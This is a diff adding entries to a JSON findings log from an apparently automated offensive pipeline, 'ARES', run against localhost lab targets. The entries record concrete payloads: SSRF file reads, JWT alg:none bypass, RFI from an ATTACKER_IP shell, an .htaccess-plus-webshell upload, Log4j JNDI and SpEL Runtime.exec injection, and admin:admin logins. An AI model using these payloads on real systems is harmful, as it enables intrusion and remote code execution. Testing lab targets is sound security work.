@@ -117,5 +117,179 @@
     "chain": [],
     "flag_captured": false,
     "notes": "Discovered by ARES pipeline on http://localhost:9090"
+  },
+  {
+    "id": "ARES-0007",
+    "discovered": "2026-04-12T05:07:55.128494+00:00",
+    "target": "http://localhost:9003",
+    "target_type": "web",
+    "vuln_type": "ssrf",
+    "endpoint": "/api/proxy",
+    "param": "url",
+    "payload": "file:///etc/hostname",
+    "bypass_technique": "{\"error\":\"Protocol not allowed\"}",
+    "confirmation": "{\"error\":\"Protocol not allowed\"}",
+    "severity": "high",
+    "rce": false,
+    "chain": [
+      "local_passwd",
+      "local_shadow",
+      "local_flag",
+      "local_flag2",
+      "proc_environ",
+      "internal_web",
+      "internal_alt",
+      "internal_mysql",
+      "cloud_metadata",
+      "cloud_creds",
+      "redis"
+    ],
+    "flag_captured": false,
+    "notes": "Discovered by ARES pipeline on http://localhost:9003"
+  },
+  {
+    "id": "ARES-0008",
+    "discovered": "2026-04-12T05:19:45Z",
+    "target": "http://localhost:9003",
+    "target_type": "Node.js/Express",
+    "vuln_type": "jwt_bypass",
+    "endpoint": "/api/admin",
+    "param": "?token=",
+    "payload": "JWT with alg:none (no signature)",
+    "bypass_technique": "JWT library accepts alg:none \u2014 signature verification skipped",
+    "confirmation": "admin_access granted",
+    "severity": "critical",
+    "rce": false,
+    "chain": [
+      "jwt_none",
+      "admin_bypass"
+    ],
+    "flag_captured": false,
+    "notes": "Grants full admin access. Node-serialize endpoint also present but filtered"
+  },
+  {
+    "id": "ARES-0009",
+    "discovered": "2026-04-12T05:19:45Z",
+    "target": "http://localhost:9005",
+    "target_type": "PHP/Apache",
+    "vuln_type": "rfi",
+    "endpoint": "/?action=files",
+    "param": "f=http://ATTACKER_IP:PORT/shell.txt",
+    "payload": "Remote PHP file via include() with allow_url_include=On",
+    "bypass_technique": "WAF blocks php:// data:// but not http:// \u2014 include() fetches remote PHP",
+    "confirmation": "uid=33(www-data)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "rfi",
+      "include_remote_php",
+      "RCE"
+    ],
+    "flag_captured": false,
+    "notes": "Requires attacker-controlled HTTP server. WAF blocks local wrappers but not remote includes"
+  },
+  {
+    "id": "ARES-0010",
+    "discovered": "2026-04-12T05:19:45Z",
+    "target": "http://localhost:9008",
+    "target_type": "PHP/Apache",
+    "vuln_type": "file_upload",
+    "endpoint": "/?action=upload",
+    "param": "multipart file upload",
+    "payload": "Upload .htaccess (AddType php .inc) then upload shell.inc",
+    "bypass_technique": ".htaccess upload enables .inc as PHP. Blocklist misses .inc extension",
+    "confirmation": "uid=33(www-data)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "htaccess_upload",
+      "inc_webshell",
+      "RCE"
+    ],
+    "flag_captured": false,
+    "notes": "Two-step: first upload .htaccess to enable new extension, then upload webshell"
+  },
+  {
+    "id": "ARES-0011",
+    "discovered": "2026-04-12T05:22:16Z",
+    "target": "http://localhost:9006",
+    "target_type": "Java",
+    "vuln_type": "expression_injection",
+    "endpoint": "/api/eval",
+    "param": "expr",
+    "payload": "${runtime}",
+    "bypass_technique": "Expression language evaluates Runtime class reference",
+    "confirmation": "uid=0(root)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "expression_eval",
+      "Runtime.exec",
+      "RCE_as_root"
+    ],
+    "flag_captured": false,
+    "notes": "5 RCE vectors: expr eval, Log4j JNDI, SpEL header, direct cmd, User-Agent injection"
+  },
+  {
+    "id": "ARES-0012",
+    "discovered": "2026-04-12T05:22:16Z",
+    "target": "http://localhost:9006",
+    "target_type": "Java",
+    "vuln_type": "log4j_jndi",
+    "endpoint": "/api/log",
+    "param": "User-Agent header",
+    "payload": "${jndi:ldap://evil/a} in User-Agent",
+    "bypass_technique": "Log4j-style JNDI lookup triggers Runtime.exec",
+    "confirmation": "uid=0(root)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "header_injection",
+      "jndi_lookup",
+      "RCE_as_root"
+    ],
+    "flag_captured": false,
+    "notes": "Injects via User-Agent header to log endpoint"
+  },
+  {
+    "id": "ARES-0013",
+    "discovered": "2026-04-12T05:22:16Z",
+    "target": "http://localhost:9006",
+    "target_type": "Java",
+    "vuln_type": "spel_injection",
+    "endpoint": "/api/config",
+    "param": "spring.cloud.function.routing-expression header",
+    "payload": "T(java.lang.Runtime).getRuntime().exec(\"id\")",
+    "bypass_technique": "Spring Cloud Function SpEL evaluation via routing header",
+    "confirmation": "uid=0(root)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "header_injection",
+      "spel_eval",
+      "RCE_as_root"
+    ],
+    "flag_captured": false,
+    "notes": "Classic Spring4Shell-style attack via routing expression header"
+  },
+  {
+    "id": "ARES-0014",
+    "discovered": "2026-04-12T05:22:16Z",
+    "target": "http://localhost:9010",
+    "target_type": "WordPress",
+    "vuln_type": "default_creds",
+    "endpoint": "/wp-login.php",
+    "param": "log+pwd",
+    "payload": "admin:admin",
+    "bypass_technique": "Default credentials never changed",
+    "confirmation": "Dashboard access",
+    "severity": "high",
+    "rce": false,
+    "chain": [
+      "default_creds",
+      "admin_access"
+    ],
+    "flag_captured": false,
+    "notes": "Hardened WP \u2014 theme/plugin editors disabled, no RCE escalation path found"
   }
 ]
